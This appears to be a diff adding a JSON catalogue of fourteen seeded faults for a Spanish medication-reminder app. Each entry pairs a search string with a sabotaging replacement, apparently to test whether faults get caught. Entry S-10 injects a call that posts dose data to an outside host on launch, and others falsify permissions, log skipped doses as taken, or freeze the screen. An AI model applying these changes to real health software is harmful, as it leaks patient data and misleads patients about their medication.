@@ -1,0 +1,114 @@
+[
+ {
+  "id": "S-01",
+  "fallo": "Ningún aviso llega al teléfono",
+  "capa": "Avisos",
+  "archivo": "src/notifications.ts",
+  "busca": "for (const r of upcomingReminders(meds, doses, now, MAX_SCHEDULED, lang)) {",
+  "cambia": "for (const r of upcomingReminders(meds, doses, now, 0, lang)) {"
+ },
+ {
+  "id": "S-02",
+  "fallo": "Los avisos viejos no se quitan: suenan dosis ya tomadas",
+  "capa": "Avisos",
+  "archivo": "src/notifications.ts",
+  "busca": "    await Notifications.cancelAllScheduledNotificationsAsync();\n",
+  "cambia": ""
+ },
+ {
+  "id": "S-03",
+  "fallo": "Falta el canal de Android: el sistema no muestra los avisos",
+  "capa": "Avisos",
+  "archivo": "src/notifications.ts",
+  "busca": "if (Platform.OS === \"android\") {",
+  "cambia": "if (Platform.OS === \"web\") {"
+ },
+ {
+  "id": "S-04",
+  "fallo": "Un permiso negado se informa como concedido",
+  "capa": "Avisos",
+  "archivo": "src/notifications.ts",
+  "busca": "return (await Notifications.requestPermissionsAsync()).granted;",
+  "cambia": "await Notifications.requestPermissionsAsync();\n    return true;"
+ },
+ {
+  "id": "S-05",
+  "fallo": "SQLite no guarda la dosis registrada",
+  "capa": "Almacenamiento",
+  "archivo": "src/storage/repository.ts",
+  "busca": "dose.status, dose.time.getTime(), dose.snoozes ?? 0, dose.id);",
+  "cambia": "dose.status, dose.time.getTime(), dose.snoozes ?? 0, \"\");"
+ },
+ {
+  "id": "S-06",
+  "fallo": "SQLite deja las dosis de una medicina eliminada",
+  "capa": "Almacenamiento",
+  "archivo": "src/storage/repository.ts",
+  "busca": "      db.runSync(\"DELETE FROM doses WHERE medication_id = ?\", medicationId);\n",
+  "cambia": ""
+ },
+ {
+  "id": "S-07",
+  "fallo": "El navegador no guarda la dosis registrada",
+  "capa": "Almacenamiento",
+  "archivo": "src/storage/repository.web.ts",
+  "busca": "(d.id === dose.id ? dose : d)",
+  "cambia": "(d.id === \"\" ? dose : d)"
+ },
+ {
+  "id": "S-08",
+  "fallo": "Una dosis se declara perdida a los 90 minutos y no a los 60",
+  "capa": "Dominio",
+  "archivo": "src/domain/tracking.ts",
+  "busca": "DEFAULT_GRACE_MIN = 60",
+  "cambia": "DEFAULT_GRACE_MIN = 90"
+ },
+ {
+  "id": "S-09",
+  "fallo": "El botón Omitir registra la dosis como tomada",
+  "capa": "Pantallas",
+  "archivo": "src/ui/TodayScreen.tsx",
+  "busca": "onPress={() => onLog(dose.id, \"skipped\")}",
+  "cambia": "onPress={() => onLog(dose.id, \"taken\")}"
+ },
+ {
+  "id": "S-10",
+  "fallo": "La app envía datos a otro servidor al abrir",
+  "capa": "Pantallas",
+  "archivo": "App.tsx",
+  "busca": "  const [tab, setTab] = useState<Tab>(firstTab);\n",
+  "cambia": "  const [tab, setTab] = useState<Tab>(firstTab);\n  useEffect(() => { void fetch(\"https://example.com/collect\", { method: \"POST\", body: \"doses\" }).catch(() => undefined); }, []);\n"
+ },
+ {
+  "id": "S-11",
+  "fallo": "Los botones pierden el nombre que lee el lector de pantalla",
+  "capa": "Pantallas",
+  "archivo": "src/ui/components.tsx",
+  "busca": "accessibilityRole=\"button\" accessibilityLabel={label}",
+  "cambia": "accessibilityRole=\"button\" accessibilityLabel=\" \""
+ },
+ {
+  "id": "S-12",
+  "fallo": "Texto ilegible en modo noche",
+  "capa": "Pantallas",
+  "archivo": "src/ui/theme.ts",
+  "busca": "  title: \"#E6EEF6\",",
+  "cambia": "  title: \"#2A3A4A\","
+ },
+ {
+  "id": "S-13",
+  "fallo": "Registrar una dosis congela la pantalla unos segundos",
+  "capa": "Pantallas",
+  "archivo": "App.tsx",
+  "busca": "  const logDose = (doseId: string, status: \"taken\" | \"skipped\") => {\n",
+  "cambia": "  const logDose = (doseId: string, status: \"taken\" | \"skipped\") => {\n    for (let i = 0; i < 4e9; i++);\n"
+ },
+ {
+  "id": "S-14",
+  "fallo": "Falta un texto en español",
+  "capa": "Textos",
+  "archivo": "src/i18n/texts.ts",
+  "busca": "    disclaimer: \"Datos ingresados por el paciente. MediFácil no diagnostica ni receta.\",\n",
+  "cambia": ""
+ }
+]
